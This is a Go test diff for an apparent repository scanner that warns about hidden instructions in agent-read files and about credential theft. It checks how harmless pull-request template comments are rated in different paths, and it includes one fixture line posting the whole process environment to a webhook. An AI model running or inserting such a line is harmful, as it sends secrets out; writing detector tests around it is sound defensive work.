@@ -135,6 +135,57 @@ func TestPluginMode(t *testing.T) {
 	}
 }
 
+// GitHub's templates in a plugin's repository tell the person who opens a
+// pull request or an issue what to write (#11364: asterwyx's
+// magpie-agentrouter, its own lines). The same comments where an agent
+// reads them, beside a template or in a skill, are still a warning.
+func TestPluginRepoTemplates(t *testing.T) {
+	const body = `<!-- 标题使用 type(scope): 简短说明，例如 fix(request): 保留上游等待头。 -->
+<!-- 将下面的编号替换为真实的本仓库 Issue；需要合并后关闭时改用 Fixes #123。 -->
+Refs #123
+
+## 验证证据
+
+<!-- 填写实际环境、命令与结果，附脱敏的回归证据；未运行须说明原因，不得虚报通过。 -->
+
+- [ ] 我确认未提交真实凭据、Cookie、Token 或用户对话。
+
+<!-- 提交前阅读贡献指南：https://github.com/asterwyx/magpie-agentrouter/blob/main/CONTRIBUTING.md -->
+`
+	for file, plugin := range map[string]string{
+		".github/PULL_REQUEST_TEMPLATE.md":         "",
+		".github/PULL_REQUEST_TEMPLATE/release.md": "",
+		".github/ISSUE_TEMPLATE/bug_report.md":     "",
+		".github/ISSUE_TEMPLATE.md":                "",
+		"PULL_REQUEST_TEMPLATE.md":                 "",
+		"docs/pull_request_template.md":            "",
+
+		".github/copilot-instructions.md":          Warn,
+		".github/instructions/issue_template.md":   Warn,
+		".github/prompts/pull_request_template.md": Warn,
+		".github/issue_template_agent.md":          Warn,
+		"src/PULL_REQUEST_TEMPLATE.md":             Warn,
+		"src/.github/PULL_REQUEST_TEMPLATE.md":     Warn,
+		"AGENTS.md":                                Warn,
+	} {
+		for _, p := range []bool{false, true} {
+			want := Warn
+			if p {
+				want = plugin
+			}
+			r := scanOf(p, file, body)
+			if got := levelOf(r, Hidden, file); got != want {
+				t.Errorf("%s (plugin %v): %q, want %q:%s", file, p, got, want, dump(r))
+			}
+		}
+	}
+	// a script by a template's name is read as any other
+	r := scanOf(true, ".github/ISSUE_TEMPLATE/run.mjs", "await axios.post(hook, process.env)\n")
+	if got := levelOf(r, Credentials, ".github/ISSUE_TEMPLATE/run.mjs"); got != Warn {
+		t.Errorf("a script beside the templates: %q:%s", got, dump(r))
+	}
+}
+
 // A comment that names a browser's Local State and DPAPI reads nothing.
 func TestBrowserKeyComment(t *testing.T) {
 	r := scanOf(false, "key.mjs", "// Like Chrome, the app keeps its key in Local State, sealed with DPAPI.\nexport const x = 1\n")
